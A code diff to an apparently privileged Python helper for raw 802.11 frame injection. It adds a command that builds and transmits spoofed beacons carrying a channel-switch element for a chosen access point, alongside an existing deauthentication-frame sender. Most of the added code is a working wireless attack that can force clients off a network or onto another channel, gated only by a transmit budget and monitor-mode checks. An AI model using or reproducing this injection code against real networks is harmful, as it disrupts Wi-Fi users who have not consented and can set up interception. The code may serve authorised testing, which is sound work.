@@ -18,6 +18,15 @@ MAC = re.compile(rb"[0-9A-Fa-f]{2}(?::[0-9A-Fa-f]{2}){5}")
 def mac_bytes(text):
     return bytes.fromhex(text.decode("ascii").replace(":", ""))
 
+def channel_for_frequency(mhz):
+    if mhz == 2484: return 14
+    if mhz == 5935: return 2
+    if 2412 <= mhz <= 2472 and (mhz - 2407) % 5 == 0: return (mhz - 2407) // 5
+    if 4910 <= mhz <= 4980 and mhz % 5 == 0: return (mhz - 4000) // 5
+    if 5000 < mhz < 5925 and mhz % 5 == 0: return (mhz - 5000) // 5
+    if 5955 <= mhz <= 7115 and mhz % 5 == 0: return (mhz - 5950) // 5
+    return 0
+
 def deauth_frame(bssid, target, from_ap=True, sequence=0):
     """Build a minimal radiotap + 802.11 deauthentication frame (reason 7)."""
     ap = mac_bytes(bssid)
@@ -27,6 +36,66 @@ def deauth_frame(bssid, target, from_ap=True, sequence=0):
     sequence_control = ((sequence & 0xfff) << 4).to_bytes(2, "little")
     dot11 = b"\xc0\x00\x00\x00" + receiver + sender + ap + sequence_control + b"\x07\x00"
     return radiotap + dot11
+
+
+def csa_frame(bssid, ssid, source_channel, target_channel, source_frequency=2437,
+              beacon_interval=100, capability=0x0031, sequence=0):
+    """Build a radiotap + spoofed beacon carrying a channel-switch IE."""
+    ap = mac_bytes(bssid)
+    radiotap = b"\x00\x00\x08\x00\x00\x00\x00\x00"
+    sequence_control = ((sequence & 0xfff) << 4).to_bytes(2, "little")
+    header = b"\x80\x00\x00\x00" + b"\xff" * 6 + ap + ap + sequence_control
+    fixed = (int(time.monotonic() * 1000000) & ((1 << 64) - 1)).to_bytes(8, "little")
+    fixed += beacon_interval.to_bytes(2, "little") + capability.to_bytes(2, "little")
+    tags = b"\x00" + bytes([len(ssid)]) + ssid
+    tags += (b"\x01\x08\x82\x84\x8b\x96\x24\x30\x48\x6c" if source_frequency < 3000 else
+             b"\x01\x08\x8c\x12\x98\x24\xb0\x48\x60\x6c")
+    if source_frequency < 3000:
+        tags += b"\x03\x01" + bytes([source_channel])
+    tags += b"\x25\x03\x01" + bytes([target_channel]) + b"\xff"
+    return radiotap + header + fixed + tags
+
+def parse_csa_request(request, budget):
+    match = re.fullmatch(rb"CSA (" + MAC.pattern +
+        rb") ([1-9][0-9]{3,4}) ([1-9][0-9]{3,4}) ([1-9][0-9]{0,4}) ([0-9]{1,5}) (-|[0-9A-Fa-f]{2,64}) ([1-3])\n", request)
+    if not match:
+        raise ValueError("Invalid request")
+    bssid, source_frequency, target_frequency, interval, capability, ssid_hex, rounds = match.groups()
+    bssid = bssid.lower()
+    if bssid in (b"00:00:00:00:00:00", b"ff:ff:ff:ff:ff:ff") or int(bssid[:2], 16) & 1:
+        raise ValueError("Invalid AP")
+    source_frequency, target_frequency = int(source_frequency), int(target_frequency)
+    source, target = channel_for_frequency(source_frequency), channel_for_frequency(target_frequency)
+    interval, capability, rounds = int(interval), int(capability), int(rounds)
+    source_band = 0 if source_frequency < 3000 else 1 if source_frequency < 5925 else 2
+    target_band = 0 if target_frequency < 3000 else 1 if target_frequency < 5925 else 2
+    if (not source or not target or source_frequency == target_frequency or
+            source_band != target_band or source_band == 2 or
+            interval > 65535 or capability > 65535):
+        raise ValueError("Invalid CSA fields")
+    ssid = b"" if ssid_hex == b"-" else bytes.fromhex(ssid_hex.decode("ascii"))
+    expected = rounds * 2
+    if expected > budget:
+        raise ValueError("Transmit budget exhausted")
+    return (bssid, ssid, source_frequency, target_frequency, source, target,
+            interval, capability, rounds, expected)
+
+def transmit_csa(name, bssid, ssid, source_frequency, source, target, interval, capability, rounds):
+    sent = 0
+    with socket.socket(socket.AF_PACKET, socket.SOCK_RAW, socket.htons(3)) as radio:
+        radio.settimeout(1.0)
+        radio.bind((name, 0))
+        for _ in range(rounds):
+            for _ in range(2):
+                frame = csa_frame(bssid, ssid, source, target, source_frequency, interval, capability, sent)
+                try:
+                    if radio.send(frame) != len(frame):
+                        return sent
+                except OSError:
+                    return sent
+                sent += 1
+                time.sleep(0.02)
+    return sent
 
 def parse_deauth_request(request, budget):
     match = re.fullmatch(rb"DEAUTH (" + MAC.pattern + rb") (" + MAC.pattern + rb") ([1-3])\n", request)
@@ -107,8 +176,8 @@ def lease(name):
             allowed = {int(match.group(1)) for line in modes.splitlines()
                        if "(disabled)" not in line
                        and (match := re.match(r"\s*\* (\d+)(?:\.0+)? MHz \[", line))}
-            deauth_budget = 96
-            while request := sys.stdin.buffer.readline(96):
+            transmit_budget = 96
+            while request := sys.stdin.buffer.readline(128):
                 if socket.if_nametoindex(name) != index or (link / "phy80211").resolve() != phy:
                     break
                 if request == b"CAPTURE\n":
@@ -125,14 +194,34 @@ def lease(name):
                     continue
                 if request.startswith(b"DEAUTH "):
                     try:
-                        bssid, target, rounds, expected = parse_deauth_request(request, deauth_budget)
+                        bssid, target, rounds, expected = parse_deauth_request(request, transmit_budget)
                         if not re.search(r"^\s*type monitor$", run(IW, "dev", name, "info"), re.M):
                             raise ValueError("Monitor mode required")
-                        deauth_budget -= expected
+                        transmit_budget -= expected
                         sent = transmit_deauth(name, bssid, target, rounds)
                         if sent != expected:
                             raise OSError("Unexpected transmit count")
                         print(f"SENT {sent}", flush=True)
+                    except (OSError, ValueError, subprocess.SubprocessError) as error:
+                        print(str(error) if isinstance(error, ValueError) else "Transmit failed", flush=True)
+                    continue
+                if request.startswith(b"CSA "):
+                    try:
+                        parsed = parse_csa_request(request, transmit_budget)
+                        (bssid, ssid, source_frequency, target_frequency, source, target,
+                         interval, capability, rounds, expected) = parsed
+                        if source_frequency not in allowed or target_frequency not in allowed:
+                            raise ValueError("Channel unavailable")
+                        info = run(IW, "dev", name, "info")
+                        if not re.search(r"^\s*type monitor$", info, re.M):
+                            raise ValueError("Monitor mode required")
+                        tuned = re.search(r"^\s*channel \d+ \((\d+) MHz\)", info, re.M)
+                        if not tuned or int(tuned[1]) != source_frequency:
+                            raise ValueError("Source channel not tuned")
+                        transmit_budget -= expected
+                        sent = transmit_csa(name, bssid, ssid, source_frequency, source, target,
+                                            interval, capability, rounds)
+                        print(f"SENT {sent}" if sent == expected else f"PARTIAL {sent}", flush=True)
                     except (OSError, ValueError, subprocess.SubprocessError) as error:
                         print(str(error) if isinstance(error, ValueError) else "Transmit failed", flush=True)
                     continue
